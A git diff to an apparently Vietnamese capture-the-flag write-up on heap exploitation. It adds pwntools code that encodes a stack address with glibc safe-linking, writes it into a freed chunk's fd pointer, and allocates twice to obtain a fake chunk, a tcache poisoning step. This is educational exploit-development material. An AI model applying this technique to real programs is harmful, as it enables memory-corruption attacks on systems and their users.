@@ -781,7 +781,7 @@ Name chỉ cho phép nhập 10 bytes, nếu đặt địa chỉ fake chunk ở n
 ```py
 pos=heap_leak+0x2f0  #vị trí fd pointer
 target=stack_leak-0x10  #vị trí ghi đè
-xor=target^(pos>>12)  #mã hóa safe-linking
+fake_chunk=target^(pos>>12)  #mã hóa safe-linking
 ```
 
 Bây giờ free thêm 1 chunk nữa để đẩy cho bins có 2 phần tử hợp lệ:
@@ -793,14 +793,29 @@ p.sendlineafter(b'>',b'0')
 
 <img width="661" height="283" alt="image" src="https://github.com/user-attachments/assets/1a4d425c-25ba-4bbf-999b-98cc892463a0" />
 
-Sau đó 
+Sau đó đưa fake chunk vào fd pointer:
 
-
+```py
 p.sendlineafter(b'>',b'3')
 p.sendlineafter(b'>',b'0')
-p.sendlineafter(b'>',p64(xor))
+p.sendlineafter(b'>',p64(fake_chunk))
 p.sendlineafter(b'>',b'a')
 ```
+
+<img width="883" height="530" alt="image" src="https://github.com/user-attachments/assets/c48567b7-69d5-4523-92d1-146974137ee6" />
+
+Khi đã đẩy được fake chunk vào bins thì malloc chunk đầu để đẩy fake chunk lên đầu. Malloc lần nữa để lấy fake chunk.
+
+```py
+p.sendlineafter(b'>',b'1')  #malloc chunk đầu
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'1')  #tạo fake chunk 
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+```
+
 
 # RESULT
 
